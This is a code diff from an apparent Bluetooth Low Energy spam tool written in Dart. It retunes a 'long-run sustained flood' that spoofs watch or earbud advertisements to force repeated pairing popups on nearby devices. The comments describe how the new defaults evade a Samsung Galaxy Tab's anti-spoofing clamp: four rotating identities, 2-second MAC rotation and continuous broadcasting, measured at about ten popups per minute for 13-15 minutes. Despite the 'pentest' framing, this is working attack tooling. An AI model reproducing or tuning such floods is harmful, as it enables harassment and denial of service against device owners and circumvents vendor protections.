@@ -4656,10 +4656,15 @@ class BleProvider extends ChangeNotifier {
 
   /// Start the LONG-RUN sustained flood: apply the equilibrium pacing (tune 0x7A) then start
   /// [attack] (watch-fixed 0x0B or earbud-fixed 0x07). Push-to-start; stop with stopBleSpam().
-  /// Params default to the bench-proven equilibrium: cast 3, dwell 4s, cooldown 45s, 50s burst /
-  /// 30s quiet — zero spoofing blocks sustained 15 min+ per fresh phone.
+  /// Params default to the Samsung Galaxy Tab pentest optimum: cast 4 (sits exactly at the
+  /// distinct-device clamp ceiling — ≤4 stable identities sustain flat indefinitely, 5+ trips),
+  /// dwell 2s (fastest MAC rotation that didn't drop advertisements), continuous (burst/quiet 0 —
+  /// the clamp is device-count-based, not a rate limiter, so pacing only wasted airtime).
+  /// Measured ~10 popups/min flat 13-15 min on the Galaxy Tab; cast4 is still ≤ the Pixel clamp,
+  /// so no regression expected there. cooldown 45s retained for the self-exclusion reset cycle.
+  /// NEEDS RETEST on the test device before trusting the new rate — see docs/CHANGELOG-v2.md.
   Future<bool> startLongRunSpam(int attack,
-      {int cast = 3, int dwellSec = 4, int cooldownSec = 45, int burstSec = 50, int quietSec = 30}) async {
+      {int cast = 4, int dwellSec = 2, int cooldownSec = 45, int burstSec = 0, int quietSec = 0}) async {
     await sendBinaryCommand(FirmwareBinaryProtocol.createBleSpamTuneCommand(
       intervalMs: 20, cast: cast, appleVariant: 0, dwellSec: dwellSec,
       cooldownSec: cooldownSec, burstSec: burstSec, quietSec: quietSec));
